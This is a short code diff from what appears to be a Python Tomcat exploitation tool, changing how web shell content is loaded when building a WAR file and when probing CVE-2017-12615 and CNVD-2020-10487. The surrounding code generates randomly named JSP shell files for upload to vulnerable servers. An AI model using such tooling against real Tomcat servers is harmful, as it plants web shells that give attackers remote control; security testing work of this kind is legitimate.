@@ -23,7 +23,7 @@ from bs4 import BeautifulSoup
 from colorama import Fore, Style
 from requests.auth import HTTPBasicAuth
 
-from common.common import getRandomUserAgent
+from common.common import getRandomUserAgent, get_shell_content
 from model.Tomcat import Tomcat
 from pocs.cve_2024_50379 import check_cve_2024_50379
 
@@ -130,7 +130,7 @@ def generate_war(config):
     返回:
         tuple: 包含WAR文件名、随机字符串和JSP文件名的元组
     """
-    shell_content = config['files'].get('shell_file_content', '<%-- 默认的 shell 内容 --%>')
+    shell_content = get_shell_content(config) or '<%-- 默认的 shell 内容 --%>'
     random_string = generate_random_string()
     war_file_name = f"{random_string}.war"
     shell_file_name = f"{generate_random_string()}.jsp"
@@ -448,7 +448,7 @@ def check_cve_2017_12615_and_cnvd_2020_10487(url, config):
     try:
         # 生成随机JSP文件名和shell内容
         jsp_file_name = f"{generate_random_string()}.jsp"
-        shell_file_content = config['files'].get('shell_file_content', '<%-- 默认的 shell 内容 --%>')
+        shell_file_content = get_shell_content(config) or '<%-- 默认的 shell 内容 --%>'
 
         headers = {
             "User-Agent": getRandomUserAgent(),
